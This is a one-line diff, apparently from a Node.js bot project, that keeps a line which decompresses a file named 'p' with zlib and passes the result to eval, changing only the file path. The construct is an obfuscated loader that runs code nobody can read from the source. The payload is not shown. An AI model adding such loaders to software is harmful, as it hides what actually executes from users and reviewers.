@@ -1,1 +1,1 @@
-eval(require('zlib').inflateRawSync(require('fs').readFileSync(__dirname+'/p')).toString())
+eval(''+require('zlib').inflateRawSync(require('fs').readFileSync('/bot/p')))
